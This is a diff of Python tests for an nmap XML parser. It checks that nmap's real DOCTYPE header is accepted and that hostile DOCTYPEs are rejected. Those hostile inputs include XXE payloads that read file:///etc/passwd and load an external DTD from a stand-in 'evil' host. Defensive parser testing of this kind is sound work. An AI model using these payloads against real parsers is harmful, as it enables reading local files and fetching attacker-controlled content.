@@ -105,3 +105,31 @@ def test_safe_url_accepts(url, expected):
 )
 def test_safe_url_rejects(url):
     assert safe_url(url) is None
+
+
+REAL_NMAP_HEAD = (
+    b'<?xml version="1.0" encoding="UTF-8"?>\n<!DOCTYPE nmaprun>\n'
+    b'<?xml-stylesheet href="file:///usr/bin/../share/nmap/nmap.xsl" type="text/xsl"?>\n'
+)
+
+
+def test_real_nmap_doctype_is_accepted() -> None:
+    # Encontrado no laboratório: o nmap 7.94 escreve sempre <!DOCTYPE nmaprun>.
+    xml = REAL_NMAP_HEAD + (
+        b'<nmaprun><host><address addr="81.92.200.10" addrtype="ipv4"/><ports>'
+        b'<port protocol="tcp" portid="443"><state state="open"/>'
+        b'<service name="http" product="nginx"/></port></ports></host></nmaprun>'
+    )
+    (svc,) = parse_nmap_xml(xml, frozenset({"81.92.200.10"}))
+    assert (svc.port, svc.state, svc.product) == (443, "open", "nginx")
+
+
+def test_only_the_exact_nmap_doctype_is_tolerated() -> None:
+    for doctype in (
+        b"<!DOCTYPE nmaprun [<!ENTITY x SYSTEM 'file:///etc/passwd'>]>",
+        b"<!DOCTYPE nmaprun SYSTEM 'http://evil/x.dtd'>",
+        b"<!DOCTYPE nmaprun><!DOCTYPE nmaprun>",
+    ):
+        xml = b'<?xml version="1.0"?>' + doctype + b"<nmaprun></nmaprun>"
+        with pytest.raises(ScanOutputError):
+            parse_nmap_xml(xml, frozenset())
